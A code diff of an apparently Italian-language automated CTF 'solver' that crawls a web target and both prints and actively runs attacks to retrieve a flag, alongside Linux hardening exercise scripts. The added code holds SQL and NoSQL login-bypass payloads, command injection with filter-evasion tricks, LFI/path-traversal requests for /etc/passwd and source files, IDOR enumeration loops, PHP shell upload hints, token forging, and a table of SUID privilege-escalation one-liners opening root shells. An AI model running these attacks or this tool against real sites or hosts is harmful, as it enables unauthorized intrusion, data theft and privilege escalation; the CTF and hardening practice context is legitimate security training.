+        if sql_like:
+            rows = ["    # il login si aggira con una SQL injection nel campo:",
+                    "    # [1] commenta il resto della query ed entra come admin",
+                    c(f"\"{fld}=admin'-- -\""),
+                    "    # [2] oppure condizione sempre vera",
+                    c(f"\"{fld}=' OR '1'='1' -- -\"")]
+            if haspw:
+                rows += ["    # [3] se e' Mongo/JSON (NoSQL): operatore $ne (diverso da nulla)",
+                         c(f"'{fld}[$ne]='")]
+            rows.append("    # successo = entri nell'area riservata / compare flag{...}.")
+            sects.append((f"campo '{fld}' -> SQL injection (bypass login):", rows))
+        if not exec_like and not sql_like:
+            sects.append((f"campo '{fld}' -> prova le due classi piu' comuni:", [
+                "    # [1] SQL injection (bypass login):",
+                c(f"\"{fld}=admin'-- -\""),
+                "    # [2] command injection (esecuzione comandi):",
+                c(f"'{fld}=;cat /flag*;/getflag'"),
+            ]))
+
+    for k in sorted({k for _, k in inv["params"]}):
+        sects.append((f"parametro ?{k}= -> leggi file dal server (LFI / path traversal):", [
+            f"    # il parametro ?{k}= include un file: leggilo per avere sorgente/flag.",
+            "    # [1] sorgente server-side di una pagina (poi decodifica il base64):",
+            f"    curl -s '{base}?{k}=php://filter/convert.base64-encode/resource=index.php' | base64 -d",
+            "    # [2] file di sistema (conferma che l'inclusione funziona):",
+            f"    curl -s --path-as-is '{base}?{k}=../../../../etc/passwd'",
+            "    # [3] la flag (prova i path piu' comuni):",
+            f"    curl -s '{base}?{k}=../../../../flag.txt' ; curl -s '{base}?{k}=/flag'",
+        ]))
+
+    for p in (pages or []):                              # endpoint id-based REALE -> IDOR
+        hit = next((re.sub(r'/\d+(?=$|[?/])', "/", urllib.parse.urljoin(p["url"], m)).rstrip("/") + "/"
+                    for m in re.findall(r'(?:href|src|action)=["\']([^"\'#]+)["\']', p["body"], re.I)
+                    if urllib.parse.urlsplit(urllib.parse.urljoin(p["url"], m)).netloc == sp.netloc
+                    and re.search(r'/\d+(?:$|[?/])', urllib.parse.urljoin(p["url"], m))), None)
+        if hit:
+            sects.append((f"endpoint con id {hit}<numero> -> IDOR (dati di altri utenti):", [
+                "    # cambia l'id e cerca la flag nei record altrui:",
+                f"    for i in $(seq 0 50); do curl -s '{hit}'$i; done | grep -aoE 'flag\\{{[^}}]*\\}}'"]))
+            break
+    return sects
+
+
+def _deep_analysis(start, pages, inv, got):
+    """Analisi profonda per 'flag non trovata': legge i sorgenti esposti del sito
+    (?source/.bak/.phps/php://filter), li CLASSIFICA (sink/secret/SQLi/gate) e mostra il
+    codice + le prossime mosse, poi precuoce comandi su misura dai reperti reali. Tutto
+    statico/deterministico: nessuna IA. Puo' trovare la flag gia' leggendo il sorgente."""
+    attack_source(start, pages, got)                 # legge + puo' pescare la flag
+    if got:
+        return got
+    if SRC_FOUND:
+        print("\n  [1] SORGENTE LETTO — righe che contano (dalla piu' utile):")
+        _print_source(_scan_source(SRC_FOUND), SRC_FOUND)
+        u, txt = next(iter(SRC_FOUND.items()))        # estratto breve del 1o file
+        print(f"\n  estratto di {u}:")
+        print("  | " + txt.strip()[:900].replace("\n", "\n  | "))
+    else:
+        print("\n  [1] nessun sorgente esposto (provati ?source / .bak / .phps).")
+        if inv["params"]:
+            print("      c'e' un parametro: leggi il sorgente server-side con php://filter (sotto).")
+    sects = _precooked(start, inv, pages)             # comandi/scaletta: SEMPRE, prima di attaccare
+    if sects:
+        print("\n  [2] COMANDI PRONTI (copia-incolla, gia' compilati — niente da sostituire):")
+        for header, lines in sects:
+            print()
+            _div(header)
+            for ln in lines:
+                print(ln)
+        print()
+    print()
+    for _active in (attack_cmd_shell, attack_secret_use, attack_idor_param,
+                    lambda s, i, g: attack_register_sqli(i, g),
+                    lambda s, i, g: attack_admin_seed(s, pages, i, g)):
+        _active(start, inv, got)                      # poi RIUSO ATTIVO dei reperti (puo' pescare la flag)
+        if got:
+            return got
+    return got
+
+
 def _alternatives(url, inv, frags, cand=None, pages=None):
     """Costruisce le ALTERNATIVE (menu guidato) da cio' che e' stato trovato. Ogni
     voce porta passi COPIA-INCOLLA e, dove possibile, un "run" che ESEGUE la tecnica
     dal vivo contro il sito (il guidato prova davvero ad arrivare alla flag)."""
-    base = url if url.endswith("/") else url + "/"
+    # base = ORIGIN (schema://host/): i path (IDOR, robots, .git, metodi, spider) partono
+    # da qui. Usare l'URL grezzo appiccicava query/filename ai path -> comandi rotti tipo
+    # 'index.php?page=upload.php/api/note/0'.
+    _sp = urllib.parse.urlsplit(url)
+    base = f"{_sp.scheme}://{_sp.netloc}/"
     start, pages = url, pages or []
     alts = []
+
+    # SEMPRE per prima: analisi profonda (legge i sorgenti del sito, li classifica e
+    # precuoce i comandi per QUESTA challenge). E' il passo che porta alla flag quando
+    # l'automatico non chiude.
+    alts.append({"t": "ANALISI PROFONDA: leggi i sorgenti del sito + comandi su misura",
+        "term": ["premi il numero: legge i sorgenti esposti (?source/.bak/php://filter), li",
+                 "classifica (sink/secret/SQLi/gate) e precuoce i comandi per QUESTO sito"],
+        "chrome": ["Sources (Ctrl+P): apri index/handler e i .js; cerca il sink "
+                   "(system/exec/include/eval/==/SELECT)"],
+        "run": lambda got: _deep_analysis(start, pages, inv, got)})
 
     if cand:
         alts.append({"t": "Possibili flag non standard (verifica a mano)",
@@ -2860,14 +3939,35 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
                      "scarica i .js linkati e leggili: la password/flag e' spesso li'"],
             "chrome": chrome})
 
-    alts.append({"t": "IDOR / API: id enumerabili (/api/note/<id>, /user/<id>)",
-        "term": [f"for i in $(seq 0 60); do curl -s '{base}api/note/'$i; done "
-                 "| grep -aoE 'flag\\{{[^}}]*\\}}'",
-                 f"prova anche:  {base}api/user/<id> , {base}note/<id> , {base}?id=<id>"],
-        "py": ["import urllib.request as U",
+    # endpoint id-based REALMENTE visti sul sito (no placeholder): /api/v1/order/3, ...
+    _idor_eps = []
+    for _p in pages:
+        for _m in re.findall(r'(?:href|src|action)=["\']([^"\'#]+)["\']', _p["body"], re.I):
+            _mu = urllib.parse.urljoin(_p["url"], _m)
+            if (urllib.parse.urlsplit(_mu).netloc == _sp.netloc
+                    and re.search(r'/\d+(?:$|[?/])', _mu)):
+                _idor_eps.append(re.sub(r'/\d+(?=$|[?/])', "/", _mu))   # <base>/<id>
+    _idor_eps = list(dict.fromkeys(_idor_eps))
+    if _idor_eps:                                    # usa il primo endpoint VERO trovato
+        _ep = _idor_eps[0].rstrip("/") + "/"
+        _term = [f"for i in $(seq 0 100); do curl -s '{_ep}'$i; done | grep -aoE 'flag\\{{[^}}]*\\}}'",
+                 "endpoint id-based trovati sul sito: " + ", ".join(e + "<id>" for e in _idor_eps[:5])]
+        _py = ["import urllib.request as U",
+               "for i in range(0, 120):",
+               f"    b = U.urlopen('{_ep}%d' % i).read().decode('utf-8','replace')",
+               "    if 'flag{' in b: print(i, b); break"]
+    else:
+        _term = ["nessun endpoint id-based (/<risorsa>/<numero>) trovato sul sito.",
+                 "cercalo in Network/Sources, poi enumera l'id:",
+                 f"for i in $(seq 0 60); do curl -s '{base}<endpoint>/'$i; done | grep -aoE 'flag\\{{[^}}]*\\}}'"]
+        _py = ["# individua prima l'endpoint reale (Network: chiamate con un /<numero> nell'URL)",
+               "import urllib.request as U",
                "for i in range(0, 80):",
-               f"    b = U.urlopen('{base}api/note/%d' % i).read().decode('utf-8','replace')",
-               "    if 'flag{' in b: print(b); break"],
+               "    b = U.urlopen('<endpoint>/%d' % i).read().decode('utf-8','replace')",
+               "    if 'flag{' in b: print(b); break"]
+    alts.append({"t": "IDOR / API: id enumerabili"
+                 + (f"  (visti: {_idor_eps[0]}<id>)" if _idor_eps else " (cerca /<risorsa>/<numero>)"),
+        "term": _term, "py": _py,
         "run": lambda got: attack_idor(start, pages, got),
         "chrome": ["Network: guarda le chiamate /api/... e cambia l'id nell'URL"]})
 
@@ -2910,7 +4010,7 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
             chrome.append(f"Elements: cambia  name=\"{pw[0]}\"  in  name=\"{pw[0]}[]\"  e invia")
         if visible:                               # valore forzato dal sorgente (switch/opzioni)
             chrome.append("se c'e' una <select>: Elements -> aggiungi una <option> col valore "
-                          "scritto nel sorgente (es. 'pretty please') e invialo")
+                          "ESATTO scritto nel sorgente (il valore atteso dallo switch/if) e invialo")
         if hidden:
             term.append(_form_curl(f, lambda n, ty, v: ("0" if v.lstrip("-").isdigit()
                         else "admin") if ty == "hidden" else v) + "   (prezzo/id/ruolo falsati)")
@@ -2918,16 +4018,25 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
         if hasfile:
             term.append(f"carica col campo '{hasfile}' una shell PHP (.php/.phtml) invece di un'immagine")
             chrome.append("prova a caricare un .php / .phtml al posto dell'immagine")
-        cmdf = next((n for n, ty, _ in f["fields"]
-                     if ty not in _SKIP_FIELD and _CMDI_FIELD.search(n)), None)
-        if cmdf:                                  # campo che esegue comandi (es. TIMP: cmd)
-            term.append(f"curl -s --data '{cmdf}=cat /flag.txt' '{f['action']}'   (command injection)")
-            term.append("se filtra SPAZI -> usa TAB:   --data-urlencode $'{0}=cat\\t/flag.txt'".format(cmdf))
+        # command injection: prova su OGNI campo testo (il nome non sempre lo rivela,
+        # es. 'username'); getflag/readflag inclusi perche' spesso la flag e' un eseguibile.
+        cmdf = (next((n for n, ty, _ in f["fields"]
+                      if ty not in _SKIP_FIELD and _CMDI_FIELD.search(n)), None)
+                or (visible[0] if visible else None))
+        if cmdf:
+            term.append(f"curl -s --data '{cmdf}=;cat /flag* 2>/dev/null;/getflag;/readflag' "
+                        f"'{f['action']}'   (command injection + getflag)")
+            term.append("se filtra SPAZI -> TAB/$IFS:   --data-urlencode $'{0}=cat\\t/flag.txt'"
+                        "   oppure   {0}=cat${{IFS}}/flag*".format(cmdf))
             term.append("se filtra la parola flag -> quote:   cat\\t/fl'a'g.txt   (la shell toglie gli apici)")
             term.append("se TRONCA l'output (es. 10 char) -> leggi a finestre:   "
-                        "cut\\t-c1-10\\t/fl'a'g.txt , poi -c11-20, -c21-30 ... e unisci")
-            chrome.append(f"Console:  $.post('{f['action']}',{{{cmdf}:\"cat /flag.txt\"}},r=>console.log(r))")
-        if not term:                              # form di solo invio (es. Gabibbo Says)
+                        "cut\\t-c1-10\\t/fl'a'g.txt , poi -c11-20 ... e unisci")
+            chrome.append(f"Console:  $.post('{f['action']}',{{{cmdf}:';/getflag'}},r=>console.log(r))")
+        # token/identita': se l'invio redirige a ...?token=base64(<quello-che-hai-messo>),
+        # riforgialo ad admin con la STESSA codifica (il solver lo prova gia' da solo).
+        term.append("se l'invio redirige a  ...?token=<base64/hex>  del tuo input -> "
+                    "ricodifica 'admin' allo stesso modo:  printf admin | base64  ->  &token=...")
+        if not term:                              # form di solo invio (nessun campo da compilare)
             term.append(f"curl -i -X {f['method']} '{f['action']}'   "
                         "(invia il form; aggiungi i dati chiesti dalla consegna, es. --data 'k=v')")
         chrome.append("Network: tasto destro sulla richiesta -> 'Edit and Resend' (o 'Copy as cURL')")
@@ -2944,6 +4053,7 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
                      "term": term, "py": py, "chrome": chrome,
                      "run": lambda got: (attack_type_juggle(start, inv, got),
                                          attack_sqli(start, inv, got),
+                                         attack_token_identity(start, inv, got),
                                          attack_inject(inv, got),
                                          attack_login_flow(start, inv, got),
                                          attack_tamper(start, inv, got),
@@ -2959,8 +4069,9 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
     _fields = [n for f in inv["forms"] for n, _, _ in f["fields"] if n]
     _tok = _pow_token(_txt)
     _has_pow = bool(_tok) or any(re.search(r'(?i)(pow|proof|nonce|hashcash)', n) for n in _fields)
-    _oob = _oob_signal(_txt) or any(re.search(r'(?i)(^url$|link|callback|website|^cv$)', n)
-                                    for n in _fields)
+    # OOB solo se c'e' un CAMPO dove mettere un URL (evidenza strutturale): lo scan del
+    # testo pagina dava troppi falsi positivi (una parola 'bot'/'report' qualsiasi).
+    _oob = any(re.search(r'(?i)(^url$|link|callback|website|^cv$|webhook|site)', n) for n in _fields)
     if _money or _has_pow or _oob:
         steps = []
         if _money:
@@ -3000,7 +4111,7 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
                           + ("" if sch else " (non riconosciuto)"))
             return got
 
-        alts.insert(0, {"t": "Logica di business / gate (soldi, POW, link visitato da un bot)",
+        alts.insert(1, {"t": "Logica di business / gate (soldi, POW, link visitato da un bot)",
             "steps": steps, "term": [], "py": [], "chrome": [], "run": _gate_run})
 
     if inv["params"]:
@@ -3011,8 +4122,8 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
         term = [
             f"./solver sqli '{bu}?{k}=1'                      (SQLi automatica sul parametro)",
             f"curl -s '{bu}?{k}=;id'                          (command injection)",
-            f"curl -s '{bu}?{k}=-3'                           (indice negativo: Gabibbo's friend)",
-            f"curl -s '{bu}?{k}[\\$ne]='  o  '{bu}?{k}[\\$eq]=secret'   (NoSQL)",
+            f"curl -s '{bu}?{k}=-3'                           (indice negativo: off-by-one / wrap-around)",
+            f"curl -s '{bu}?{k}[$ne]='  o  '{bu}?{k}[$eq]=secret'   (NoSQL)",
             f"curl -s '{bu}?{k}=%7B%7B7*7%7D%7D'              (SSTI: se stampa 49)",
             "--- LFI / file disclosure ---",
             f"curl -s '{bu}?{k}=php://filter/convert.base64-encode/resource=index.php' "
@@ -3059,16 +4170,6 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
             "chrome": ["jwt.io: incolla il token, cambia i claim (is_admin:true, role:admin)",
                        "Application -> Cookies: rimetti il token modificato, poi F5"]})
 
-    alts.append({"t": "Metodo HTTP / header della risposta",
-        "term": [f"curl -i '{base}'                 (leggi TUTTI gli header)",
-                 f"curl -i -X FLAG '{base}'          (metodo custom: 'e tutto una convenzione')",
-                 f"curl -i -X OPTIONS '{base}'       (metodi permessi)"],
-        "py": ["import urllib.request as U",
-               f"r = U.urlopen(U.Request('{base}', method='FLAG'))   # metodo custom",
-               "print(r.status); print(r.read().decode())"],
-        "run": lambda got: _try_methods(base, got),
-        "chrome": ["Network: clic sulla richiesta -> 'Response Headers'",
-                   "Network: 'Edit and Resend' e cambia il Method"]})
     alts.append({"t": "Link e file nascosti (sorgenti, backup, .git)",
         "term": [f"./solver spider '{url}'",
                  f"curl -s '{base}robots.txt'   e apri i path elencati",
@@ -3091,29 +4192,40 @@ def _short_cmd(cmd):
 
 def _print_alt(i, a):
     """Passi dell'alternativa scelta: Terminale e Chrome DevTools, pronti da incollare."""
-    print(f"\n--- {i}) {a['t']} ---")
+    print(f"\n=== {i}) {a['t']} ===")
     if a.get("steps"):
-        print("  RICETTA GUIDATA (passo-passo):")
+        print("\n  RICETTA GUIDATA (passo-passo):")
         k = 0
         for s in a["steps"]:
             if s.startswith("  "):
                 print(f"       {s.strip()}")
             else:
                 k += 1
-                print(f"    {k}. {s}")
+                print(f"\n    {k}. {s}")
         if not (a.get("term") or a.get("py") or a.get("chrome")):
+            print()
             return
-    print("  TERMINALE (copia-incolla):")
-    for s in a["term"]:
-        pre = "$ " if (s.split() or [""])[0] in _CMD0 else "  "
-        print(f"    {pre}{s}")
+    if a.get("term"):
+        print()
+        _div("TERMINALE (copia-incolla)")
+        first = True
+        for s in a["term"]:
+            cmd = (s.split() or [""])[0] in _CMD0
+            if cmd and not first:
+                print()                       # riga vuota tra un comando e il successivo
+            print(f"    {'$ ' if cmd else '  '}{s}")
+            first = False
     if a.get("py"):
-        print("  PYTHON (urllib, pronto da incollare/consegnare):")
+        print()
+        _div("PYTHON (urllib, pronto da consegnare)")
         for s in a["py"]:
             print(f"    | {s}")
-    print("  CHROME DevTools (F12 - Console / Elements / Network, copia-incolla):")
-    for s in a["chrome"]:
-        print(f"    > {s}")
+    if a.get("chrome"):
+        print()
+        _div("CHROME DevTools (F12: Console / Elements / Network)")
+        for s in a["chrome"]:
+            print(f"    > {s}")
+    print()
 
 
 def t_auto(url=None, src=None):
@@ -3145,6 +4257,8 @@ def t_auto(url=None, src=None):
     TRACE.clear()                      # ogni analisi riparte pulita (comandi/script)
     WIN.clear()
     HIT.clear()
+    SRC_FOUND.clear()                  # niente leak di sorgenti/secret tra challenge diverse
+    _SRC_SECRETS.clear()
     global _TARGET
     _TARGET = url
     print(f"\n[*] analizzo {url} ...")
@@ -3176,6 +4290,9 @@ def t_auto(url=None, src=None):
             WIN[:] = [(f"pezzo di flag nella risposta di {u}", _curl(u, None, "GET", {}))
                       for u in (hits or [url])]
             print(f"\n  [FLAG] {asm}   (ricomposta dai pezzi nella pagina)")
+    if not got:                                  # autosolve generale a vuoto -> cascata OVERFIT
+        print(f"\n[*] autosolve generale a vuoto: provo i {len(OVERFIT)} casi OVERFIT uno a uno ...")
+        _overfit_run(url, got)
     if got:
         print("\n[+] fatto: flag trovata (qui sopra).")
         _solved_menu()
@@ -3184,7 +4301,7 @@ def t_auto(url=None, src=None):
     # non risolta -> SOLO il menu numerato guidato
     cand = list(dict.fromkeys(c for _, b in SEEN for c in _broad_flags(b)))
     alts = _alternatives(url, AUTHED or inv, frags, cand, pages)
-    _guided_menu(alts, "web")
+    _guided_menu(alts, "web", _recon_summary(url, AUTHED or inv, pages))
 
 
 def _solved_menu():
@@ -3211,14 +4328,64 @@ def _solved_menu():
             print(" scelta non valida")
 
 
-def _guided_menu(alts, mode):
+def _recon_summary(url, inv, pages):
+    """Cosa il solver HA DAVVERO trovato: orienta la scelta della pista. Niente di
+    hardcodato: tutto estratto dall'inventario/dalle pagine di QUESTO sito."""
+    L = []
+    h0 = next((p["headers"] for p in pages if p.get("headers")), {})
+    tech = " ".join(x for x in (h0.get("Server", ""), h0.get("X-Powered-By", "")) if x)
+    if tech:
+        L.append(f"  stack:     {tech}")
+    for f in inv["forms"][:4]:
+        fl = ", ".join(f"{n}:{ty}" for n, ty, _ in f["fields"] if n) or "(nessun campo)"
+        L.append(f"  form:      {f.get('method', 'GET')} {f['action']}   [{fl}]")
+    if inv["params"]:
+        L.append("  parametri: " + ", ".join(sorted({k for _, k in inv["params"]})))
+    for n, v in inv["cookies"]:
+        if _SESS_CK.match(n) or not v:
+            continue
+        extra = ""
+        if v.startswith("eyJ") and v.count(".") >= 2:
+            extra = "  <- JWT (forgia)"
+        else:
+            try:
+                d = base64.b64decode(v + "==").decode()
+                if d.isprintable() and d != v:
+                    extra = f"  <- base64: {d[:50]}"
+            except Exception:
+                pass
+        L.append(f"  cookie:    {n}={v[:36]}{extra}")
+    eps = set()
+    for p in pages:
+        for m in re.findall(r'(?:href|src|action)=["\']([^"\'#]+)["\']', p["body"], re.I):
+            mu = urllib.parse.urljoin(p["url"], m)
+            if (urllib.parse.urlsplit(mu).netloc == urllib.parse.urlsplit(url).netloc
+                    and re.search(r'(?i)(/api/|/admin|token=|[?&]id=|[?&]file=|[?&]page='
+                                  r'|\.git|/\w+/\d+(?:$|[?/]))', mu)):
+                eps.add(mu)
+    for u in sorted(eps)[:8]:
+        L.append(f"  endpoint:  {u}")
+    for u in list(SRC_FOUND)[:3]:
+        L.append(f"  SORGENTE:  {u}   (leggibile: sink/secret gia' analizzati)")
+    return L
+
+
+def _guided_menu(alts, mode, recon=None):
     """Stampa il menu numerato pulito e gestisce il loop di azioni (comune a web e
     hardening): numero=passi, t=comandi fatti, s=salva script, e=edita, r=pagine."""
     _box("Nessuna flag in automatico — scegli una pista",
          "il tool prova da solo (login incluso) e mostra solo le risposte utili")
+    if recon:
+        print("  REPERTI (cosa ho trovato su questo sito):")
+        for line in recon:
+            print(line)
+        print()
     for i, a in enumerate(alts, 1):
         tag = "" if a.get("run") else "   (solo passi manuali)"
         print(f"  {i:>2}. {a['t']}{tag}")
+    if mode == "web":
+        print("\n  se e' una CTF ostica che non esce con nessuna pista, ULTIMA RISORSA:")
+        print("     ./solver overfit '<url>'    (prova gli exploit per-forma-nota uno a uno)")
     if not sys.stdin.isatty():         # non interattivo: stampa tutti i passi e basta
         for i, a in enumerate(alts, 1):
             _print_alt(i, a)
@@ -3403,7 +4570,8 @@ HARDEN = {
         ("apt-get install -y libpam-pwquality", "regole di complessita' password"),
         ("minlen=12 dcredit=-1 ucredit=-1 ocredit=-1  # in /etc/security/pwquality.conf", "password robuste"),
         ("PASS_MAX_DAYS 90 / PASS_MIN_DAYS 1  # in /etc/login.defs", "scadenza password"),
-        ("auth required pam_tally2.so deny=5 unlock_time=900  # lockout", "blocco dopo 5 tentativi"),
+        ("deny=5 unlock_time=900  # in /etc/security/faillock.conf (pam_faillock; tally2 RIMOSSO in Debian 13)",
+         "blocco dopo 5 tentativi: poi  pam-auth-update --enable faillock"),
     ],
     "filesystem & mount (/etc/fstab)": [
         ("mount | grep -E '/tmp|/var/tmp|/dev/shm'", "opzioni di mount attuali"),
@@ -3672,6 +4840,84 @@ sudo mkdir -p /etc/iptables && sudo sh -c 'iptables-save > /etc/iptables/rules.v
 echo "[VERIFICA]"
 sudo iptables -S | grep -q -- '--dport 22 -j ACCEPT' && sudo iptables -S | grep -q 'multiport --dports 80,443' && echo "[OK]" || { echo "[KO]"; exit 1; }
 """),
+
+ ("es19_disabilita_servizio.sh",
+  "disabilita e blocca un servizio insicuro (es. telnet/ftp): stop + disable + mask",
+  r"""SVC=telnet.socket        # >>> servizio da spegnere (es. telnet.socket, vsftpd, rsh.socket)
+PKG=""                    # >>> opzionale: nome pacchetto da rimuovere (es. telnetd), vuoto = non rimuovere
+
+sudo systemctl stop "$SVC" 2>/dev/null || true
+sudo systemctl disable "$SVC" 2>/dev/null || true
+sudo systemctl mask "$SVC" 2>/dev/null || true      # mask: non riavviabile nemmeno da dipendenze
+[ -n "$PKG" ] && sudo apt-get purge -y "$PKG" >/dev/null 2>&1 || true
+
+echo "[VERIFICA]"
+if systemctl is-enabled "$SVC" 2>/dev/null | grep -qE 'masked|disabled' || ! systemctl list-unit-files 2>/dev/null | grep -q "^$SVC"; then
+  echo "[OK] $SVC non attivabile"; else echo "[KO]"; exit 1; fi
+"""),
+
+ ("es20_cron_allowlist.sh",
+  "cron: solo gli utenti elencati possono usare crontab (cron.allow)",
+  r"""ALLOW="root alice"        # >>> utenti ammessi a cron (separati da spazio)
+
+printf '%s\n' $ALLOW | sudo tee /etc/cron.allow >/dev/null   # se esiste cron.allow, cron.deny e' ignorato
+sudo chmod 644 /etc/cron.allow
+sudo rm -f /etc/cron.deny 2>/dev/null || true
+
+echo "[VERIFICA] (un utente NON in lista deve ricevere 'not allowed')"
+for u in $ALLOW; do grep -qx "$u" /etc/cron.allow || { echo "[KO] manca $u"; exit 1; }; done
+echo "[OK] cron ristretto a: $ALLOW"
+"""),
+
+ ("es21_rimuovi_capability.sh",
+  "togli una capability pericolosa da un binario (setcap -r); elenca tutte le caps",
+  r"""BIN="<<</usr/bin/python3.11>>>"   # >>> binario da cui rimuovere le capabilities
+
+echo "[prima] capabilities presenti nel sistema:"; sudo getcap -r / 2>/dev/null
+sudo setcap -r "$BIN" 2>/dev/null || true
+
+echo "[VERIFICA]"
+if getcap "$BIN" 2>/dev/null | grep -q cap_; then echo "[KO] $BIN ha ancora capabilities"; exit 1; else echo "[OK] nessuna capability su $BIN"; fi
+"""),
+
+ ("es22_fix_nouser_nogroup.sh",
+  "trova i file senza proprietario (nouser/nogroup) e li riassegna a root",
+  r"""OUT="$HOME/nouser_list.txt"
+sudo find / -xdev \( -nouser -o -nogroup \) -not -path '/proc/*' 2>/dev/null | sort | tee "$OUT"
+while IFS= read -r f; do [ -e "$f" ] && sudo chown root:root "$f"; done < "$OUT"
+
+echo "[VERIFICA] (nessun file senza proprietario deve restare)"
+rest=$(sudo find / -xdev \( -nouser -o -nogroup \) -not -path '/proc/*' 2>/dev/null | wc -l)
+[ "$rest" -eq 0 ] && echo "[OK] bonificati $(wc -l < "$OUT") file" || { echo "[KO] restano $rest"; exit 1; }
+"""),
+
+ ("es23_togli_utente_da_gruppo.sh",
+  "rimuove un utente da un gruppo privilegiato (es. docker/sudo = privesc)",
+  r"""USER_T=alice             # >>> utente
+GRP=docker               # >>> gruppo da cui toglierlo (docker, sudo, adm...)
+
+sudo gpasswd -d "$USER_T" "$GRP" 2>/dev/null || sudo deluser "$USER_T" "$GRP" 2>/dev/null || true
+
+echo "[VERIFICA]"
+if id -nG "$USER_T" 2>/dev/null | tr ' ' '\n' | grep -qx "$GRP"; then echo "[KO] ancora nel gruppo"; exit 1; else echo "[OK] $USER_T non e' piu' in $GRP"; fi
+"""),
+
+ ("es24_lockout_faillock.sh",
+  "blocca l'account dopo N accessi falliti (pam_faillock; pam_tally2 e' rimosso in Debian 13)",
+  r"""DENY=5                   # >>> tentativi falliti prima del blocco
+UNLOCK=900               # >>> secondi di blocco
+
+CONF=/etc/security/faillock.conf
+sudo apt-get install -y libpam-modules >/dev/null 2>&1 || true
+sudo sed -i -E '/^(deny|unlock_time)/d' "$CONF" 2>/dev/null || true
+printf 'deny = %s\nunlock_time = %s\n' "$DENY" "$UNLOCK" | sudo tee -a "$CONF" >/dev/null
+# abilita il modulo nei PAM di autenticazione (Debian: pam-auth-update gestisce i common-*)
+sudo pam-auth-update --enable faillock faillock_notify 2>/dev/null || {
+  grep -q pam_faillock /etc/pam.d/common-auth || echo "[nota] aggiungi pam_faillock a /etc/pam.d/common-auth a mano"; }
+
+echo "[VERIFICA]"
+grep -qE "^deny = $DENY" "$CONF" && echo "[OK] lockout dopo $DENY tentativi ($UNLOCK s)" || { echo "[KO]"; exit 1; }
+"""),
 ]
 
 
@@ -3680,6 +4926,53 @@ def _es_list():
     for i, (fn, title, _) in enumerate(ESERCIZI, 1):
         print(f"  {i:>2}. {title}")
         print(f"       -> {fn}")
+
+
+# matcher consegna->script: lessico d'esame normalizzato sulle parole che compaiono
+# nei nomi/titoli degli esercizi (generale, deterministico, nessuna IA).
+_HSTOP = set("di a da in con su per tra fra e che non del della dei delle al allo alla ai "
+             "agli alle come solo puo puoi essere fa fare uno una un il lo la i gli le ma se "
+             "suo sua loro qual quale cui dove ogni tutti tutte senza quando sia deve devono".split())
+_HSYN = {
+    "sudoers": "sudo", "root": "sudo", "superuser": "sudo", "privilegi": "sudo",
+    "setuid": "suid", "setgid": "sgid",
+    "backdoor": "shell", "bind": "shell", "reverse": "shell", "ncat": "shell", "netcat": "shell",
+    "complessita": "pam", "maiuscola": "pam", "minuscola": "pam", "simbolo": "pam",
+    "lunghezza": "pam", "minlen": "pam", "robusta": "pam", "pwquality": "pam", "password": "pam",
+    "bootloader": "grub", "boot": "grub",
+    "scade": "scade", "scadenza": "scade", "expire": "scade", "giorni": "scade",
+    "giorno": "scade", "invecchiamento": "scade", "chage": "scade",
+    "porta": "firewall", "porte": "firewall", "iptables": "firewall", "netfilter": "firewall",
+    "scrivibile": "writable", "scrivibili": "writable", "world": "writable",
+    "servizio": "servizio", "service": "servizio", "telnet": "servizio", "ftp": "servizio",
+    "demone": "servizio", "disabilita": "disabilita", "disabilitare": "disabilita", "spegni": "disabilita",
+    "capability": "capability", "capabilities": "capability", "getcap": "capability", "setcap": "capability",
+    "proprietario": "nouser", "nogroup": "nouser", "orfani": "nouser",
+    "gruppo": "gruppo", "group": "gruppo",
+    "tentativi": "lockout", "blocca": "lockout", "falliti": "lockout", "faillock": "lockout", "tally2": "lockout",
+    "crontab": "cron", "pianificato": "cron", "pianificati": "cron",
+    "docker": "docker", "lsof": "lsof",
+}
+def _htoks(s):
+    out = []
+    for w in re.findall(r"[a-zàèéìòù0-9]+", s.lower()):
+        if len(w) > 2 and w not in _HSTOP:
+            out.append(_HSYN.get(w, w))
+    return set(out)
+
+def harden_match(text, k=3):
+    """Dato il TESTO di una consegna d'esame, restituisce [(score, idx, title, fn)] degli
+    esercizi piu' pertinenti (keyword su titolo+nome). Generale: funziona su frasi mai viste."""
+    q = _htoks(text)
+    if not q:
+        return []
+    scored = []
+    for i, (fn, title, _b) in enumerate(ESERCIZI):
+        s = 3 * len(q & _htoks(title)) + 2 * len(q & _htoks(fn))
+        if s:
+            scored.append((s, i, title, fn))
+    scored.sort(key=lambda x: (-x[0], x[1]))
+    return scored[:k]
 
 
 def _descr_text(fn, title, body):
@@ -3774,6 +5067,52 @@ def _harden_show(sel):
                 TRACE.append((f"hardening: {k} - {desc}", cmd))
 
 
+# GTFOBins offline (conoscenza generale, non overfit): binario SUID -> one-liner che
+# apre una shell root. Per l'audit e per gli esercizi 'trova/rimuovi SUID'.
+_GTFO = {
+    "bash": "bash -p",
+    "sh": "sh -p",
+    "find": "find . -exec /bin/sh -p \\; -quit",
+    "nmap": "nmap --interactive  ->  !sh   (solo nmap vecchio con --interactive)",
+    "vim": "vim -c ':!/bin/sh -p'",
+    "vi": "vi -c ':!/bin/sh -p'",
+    "nano": "nano  ->  ^R^X  reset; sh -p 1>&0 2>&0   (legge/scrive file da root)",
+    "less": "less /etc/profile  ->  !/bin/sh -p",
+    "more": "more /etc/profile  ->  !/bin/sh -p",
+    "man": "man man  ->  !/bin/sh -p",
+    "awk": "awk 'BEGIN{system(\"/bin/sh -p\")}'",
+    "gawk": "gawk 'BEGIN{system(\"/bin/sh -p\")}'",
+    "python": "python -c 'import os;os.setuid(0);os.execl(\"/bin/sh\",\"sh\",\"-p\")'",
+    "python3": "python3 -c 'import os;os.setuid(0);os.execl(\"/bin/sh\",\"sh\",\"-p\")'",
+    "perl": "perl -e 'use POSIX qw(setuid);setuid(0);exec \"/bin/sh -p\";'",
+    "ruby": "ruby -e 'Process::Sys.setuid(0);exec \"/bin/sh -p\"'",
+    "php": "php -r \"posix_setuid(0);system('/bin/sh -p');\"",
+    "node": "node -e 'process.setuid(0);require(\"child_process\").spawn(\"/bin/sh\",[\"-p\"],{stdio:[0,1,2]})'",
+    "lua": "lua -e 'os.execute(\"/bin/sh -p\")'",
